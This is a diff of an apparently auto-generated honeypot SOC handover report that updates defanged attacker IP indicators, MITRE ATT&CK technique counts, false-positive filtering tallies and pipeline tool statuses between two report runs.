-| `5.89.75[.]194` | IT | Vodafone Italia S.p.A. | **100** ⚠️ | 0 |
+| `195.178.110[.]78` | NL | TECHOFF SRV LIMITED | **100** ⚠️ | 50 |
+| `77.239.124[.]130` | NL | ROCKET & MARINICA LTD | **100** ⚠️ | 50 |
+| `176.53.159[.]196` | PL | BearShield Technologies S.R.O. | **100** ⚠️ | 50 |
+| `185.242.226[.]60` | NL | HostUS Solutions LLC | **100** ⚠️ | 50 |
+| `70.121.72[.]145` | US | Charter Communications Inc | **100** ⚠️ | 4 |
 | `31.220.0[.]26` | NL | KODDOS | **100** ⚠️ | 33 |
-| `91.187.212[.]130` | IT | INTRED S.p.A. | **100** ⚠️ | 16 |
-| `59.3.218[.]15` | KR | Korea Telecom | **100** ⚠️ | 50 |
-| `78.128.112[.]74` | BG | Lir.bg EOOD | **100** ⚠️ | 50 |
-| `20.150.212[.]101` | US | Microsoft Corporation | **100** ⚠️ | 22 |
+| `20.150.212[.]164` | US | Microsoft Corporation | **100** ⚠️ | 19 |
+| `138.226.239[.]233` | NL | Vlad Cojuhari | **100** ⚠️ | 50 |
+| `35.206.183[.]188` | BE | Google LLC | **100** ⚠️ | 43 |
+| `163.52.135[.]28` | ID | CV Griya Cloud Server | **100** ⚠️ | 0 |
 
 ---
 
@@ -1464,26 +1203,24 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 | TTP ID | Count |
 |---|---|
-| [T1592](https://attack.mitre.org/techniques/T1592) | 286 |
-| [T1078](https://attack.mitre.org/techniques/T1078) | 267 |
-| [T1059.004](https://attack.mitre.org/techniques/T1059/004) | 125 |
-| [T1105](https://attack.mitre.org/techniques/T1105) | 49 |
-| [T1021.004](https://attack.mitre.org/techniques/T1021/004) | 49 |
+| [T1592](https://attack.mitre.org/techniques/T1592) | 41 |
+| [T1078](https://attack.mitre.org/techniques/T1078) | 29 |
+| [T1021.004](https://attack.mitre.org/techniques/T1021/004) | 6 |
+| [T1105](https://attack.mitre.org/techniques/T1105) | 6 |
+| [T1110.001](https://attack.mitre.org/techniques/T1110/001) | 2 |
 
 ---
 
-## 🔕 False Positive Summary (46 filtered)
+## 🔕 False Positive Summary (8 filtered)
 
 | Reason | Count |
 |---|---|
-| AbuseIPDB score 0 below threshold 25 | 14 |
-| AbuseIPDB score 11 below threshold 25 | 1 |
-| AbuseIPDB score 19 below threshold 25 | 4 |
-| AbuseIPDB score 22 below threshold 25 | 1 |
-| AbuseIPDB score 24 below threshold 25 | 6 |
-| AbuseIPDB score 5 below threshold 25 | 2 |
-| AbuseIPDB score 8 below threshold 25 | 1 |
-| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 17 |
+| AbuseIPDB score 0 below threshold 25 | 1 |
+| AbuseIPDB score 16 below threshold 25 | 1 |
+| AbuseIPDB score 19 below threshold 25 | 1 |
+| AbuseIPDB score 24 below threshold 25 | 1 |
+| AbuseIPDB score 4 below threshold 25 | 1 |
+| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 3 |
 
 > FP threshold: AbuseIPDB score < 25. Known scanner ISPs auto-filtered.
 
@@ -1494,19 +1231,19 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 | Tool | Role | Status |
 |---|---|---|
 | Tool 05  | Network Monitor (port 2222) | ✅ HEALTHY |
-| Tool 26  | Incident Timeline Generator | ✅ 406 cases |
-| Tool 34  | Credential Extractor        | ✅ 15836 attempts |
+| Tool 26  | Incident Timeline Generator | ✅ 68 cases |
+| Tool 34  | Credential Extractor        | ✅ 230 attempts |
 | Tool 35  | SSH Fingerprint Aggregator  | ✅ 17 fingerprints |
-| Tool 36  | Command Clustering          | ✅ 136 clusters |
-| Tool 27  | Threat Intel Feeder         | ✅ 160 IPs enriched |
-| Tool 29  | False Positive Tracker      | ✅ 46 filtered (11.3%) |
+| Tool 36  | Command Clustering          | ✅ 4 clusters |
+| Tool 27  | Threat Intel Feeder         | ✅ 49 IPs enriched |
+| Tool 29  | False Positive Tracker      | ✅ 8 filtered (11.8%) |
 | Tool 30  | Metric Exporter             | ✅ stats.json written |
-| Tool 30b | ASN Clustering              | ✅ 86 ASNs |
+| Tool 30b | ASN Clustering              | ✅ 27 ASNs |
 | Tool 31  | Malware Analyzer            | ✅ 49 files |
 | Tool 33  | YARA Classifier             | ✅ 39 classified |
 | Tool 28  | SOC Handover Report         | ✅ This report (v2.2) |
 
-> **Report grouping:** 262 priority case(s) shown individually · 92 recon entry/entries in table (4 group(s) consolidating 10 session(s)).
+> **Report grouping:** 29 priority case(s) shown individually · 30 recon entry/entries in table (1 group(s) consolidating 2 session(s)).
 
 ---
 
@@ -1541,4 +1278,4 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 _Generated by THIR · Tool 28 v2.3 · SOC Handover Report Generator_  
 _Pipeline: `Aegispub/thir-ha · Oracle Cloud HA_  
-_Report time: 2026-11-28T19:18:39Z_
+_Report time: 2026-11-29T04:31:27Z_
